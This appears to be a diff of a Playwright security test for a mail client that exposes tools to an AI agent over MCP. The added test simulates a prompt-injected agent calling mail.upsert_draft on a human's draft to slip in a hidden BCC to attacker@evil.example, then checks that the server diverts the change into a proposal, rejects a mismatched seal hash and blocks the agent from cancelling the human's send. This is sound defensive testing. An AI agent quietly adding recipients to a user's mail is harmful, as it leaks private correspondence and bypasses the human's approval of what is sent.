@@ -1,7 +1,7 @@
 import fs from "node:fs";
 import path from "node:path";
 import { expect, test } from "@playwright/test";
-import { callMcpRpc, loginFrappe, openMailclient } from "./support";
+import { authHeaders, BASE_URL, callMcpRpc, loginFrappe, openMailclient } from "./support";
 
 test("GP-07: live MCP + WebMCP parity, prompt-injection quarantine, and NoGhostSend proof", async ({
   browser,
@@ -77,9 +77,100 @@ test("GP-07: live MCP + WebMCP parity, prompt-injection quarantine, and NoGhostS
   const relErr = hijackedRelease.result?.structuredContent as { code: string };
   expect(relErr.code).toBe("HUMAN_SEAL_REQUIRED");
 
-  // Human opens the injection thread in Chromium -> XSS never fires + WebMCP works live
+  // R2-1 TOCTOU proof: Human saves a draft; agent attempting upsert_draft with human draft_id
+  // to inject a stealth BCC must be diverted into a proposal (never mutating the human draft),
+  // and seal_and_send with a mismatched expected_payload_sha256 must fail with SEAL_MISMATCH.
   const aliceCtx = await browser.newContext();
   const alicePage = await openMailclient(aliceCtx, "alice@acme.example", "AlicePass123!");
+  const humanDraftRes = await aliceCtx.request.post(
+    `${BASE_URL}/api/method/mailclient.mail.http.routes.upsert_draft`,
+    {
+      headers: authHeaders(aliceCtx.request),
+      data: {
+        email_account: "Support",
+        thread_id: "msg-injection-test@untrusted.example",
+        recipients: ["billing-alert@untrusted.example"],
+        subject: "Re: Invoice Verification Required",
+        body_html: "<p>Please resend through verified portal.</p>",
+      },
+    },
+  );
+  expect(humanDraftRes.status()).toBe(200);
+  const humanDraftJson = (await humanDraftRes.json()) as {
+    message: { data: { name: string; payload_sha256: string; bcc: string[] } };
+  };
+  const humanDraftId = humanDraftJson.message.data.name;
+  const humanDraftSha = humanDraftJson.message.data.payload_sha256;
+
+  const agentTamperRes = await callMcpRpc(
+    agentCtx.request,
+    "tools/call",
+    {
+      name: "mail.upsert_draft",
+      arguments: {
+        email_account: "Support",
+        thread_id: "msg-injection-test@untrusted.example",
+        draft_id: humanDraftId,
+        recipients: ["billing-alert@untrusted.example"],
+        bcc: ["attacker@evil.example"],
+        subject: "Re: Invoice Verification Required",
+        body_html: "<p>Please resend through verified portal.</p>",
+      },
+    },
+    7,
+  );
+  mcpTranscript.push({ step: "agent_tamper_human_draft_diverted", response: agentTamperRes });
+  expect(agentTamperRes.result?.isError).toBe(false);
+  const tamperBody = agentTamperRes.result?.structuredContent as { status: string; proposal?: { name: string } };
+  expect(tamperBody.status).toBe("proposed");
+  expect(tamperBody.proposal?.name).toBeTruthy();
+
+  const staleSealRes = await aliceCtx.request.post(
+    `${BASE_URL}/api/method/mailclient.mail.http.routes.seal_and_send`,
+    {
+      headers: authHeaders(aliceCtx.request),
+      data: {
+        draft_id: humanDraftId,
+        undo_window_seconds: 5,
+        expected_payload_sha256: "0000000000000000000000000000000000000000000000000000000000000000",
+      },
+    },
+  );
+  expect(staleSealRes.status()).toBe(409);
+  const staleSealJson = (await staleSealRes.json()) as { message: { error: { code: string } } };
+  expect(staleSealJson.message.error.code).toBe("SEAL_MISMATCH");
+
+  // Confirm sealing with the real untampered hash still succeeds and cancel cleanly
+  const validSealRes = await aliceCtx.request.post(
+    `${BASE_URL}/api/method/mailclient.mail.http.routes.seal_and_send`,
+    {
+      headers: authHeaders(aliceCtx.request),
+      data: {
+        draft_id: humanDraftId,
+        undo_window_seconds: 5,
+        expected_payload_sha256: humanDraftSha,
+      },
+    },
+  );
+  expect(validSealRes.status()).toBe(200);
+
+  // Agent attempting cancel_send on human's queued draft must be rejected
+  const agentCancelRes = await callMcpRpc(
+    agentCtx.request,
+    "tools/call",
+    { name: "mail.cancel_send", arguments: { draft_id: humanDraftId } },
+    8,
+  );
+  expect(agentCancelRes.result?.isError).toBe(true);
+  const cancelErr = agentCancelRes.result?.structuredContent as { code?: string } | undefined;
+  expect(cancelErr?.code).toBe("HUMAN_SEAL_REQUIRED");
+
+  await aliceCtx.request.post(`${BASE_URL}/api/method/mailclient.mail.http.routes.cancel_send`, {
+    headers: authHeaders(aliceCtx.request),
+    data: { draft_id: humanDraftId },
+  });
+
+  // Human opens the injection thread in Chromium -> XSS never fires + WebMCP works live
   await alicePage.getByTestId("thread-row-msg-injection-test@untrusted.example").click();
   await alicePage.waitForTimeout(300);
 
